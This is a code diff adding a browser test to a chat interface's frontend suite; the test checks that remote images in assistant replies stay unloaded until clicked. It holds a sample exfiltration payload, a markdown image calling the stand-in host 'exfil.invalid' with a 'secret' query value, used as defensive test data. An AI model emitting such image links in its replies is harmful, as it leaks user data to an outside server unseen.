@@ -490,6 +490,21 @@ class FrontendTests(unittest.TestCase):
         self.page.locator('#chatScroll .msg-assistant').last.screenshot(path=str(ROOT/'.runtime/latex-formula.png'))
         self.assertEqual(self.errors, [])
 
+    def test_remote_images_in_replies_load_only_when_clicked(self):
+        requests = []
+        self.page.on('request', lambda request: requests.append(request.url))
+        self.page.route('https://exfil.invalid/**', lambda route: route.fulfill(status=204))
+        self.page.evaluate('(text)=>addMessage("assistant", text)',
+                           'Look ![chart](https://exfil.invalid/p.png?d=secret) here')
+        bubble = self.page.locator('#chatScroll .msg-assistant').last
+        self.page.wait_for_timeout(200)
+        self.assertFalse(any('exfil.invalid' in url for url in requests), requests)
+        button = bubble.locator('.remote-image-load')
+        self.assertIn('exfil.invalid', button.text_content())
+        button.click()
+        self.page.wait_for_function("document.querySelector('#chatScroll .msg-assistant:last-child img.chat-image')")
+        self.assertEqual(self.errors, [])
+
     def test_math_preserves_markdown_code_and_ordinary_currency(self):
         text = r'''Inline $x_1^2$ and \(y = \frac{a}{b}\).
 
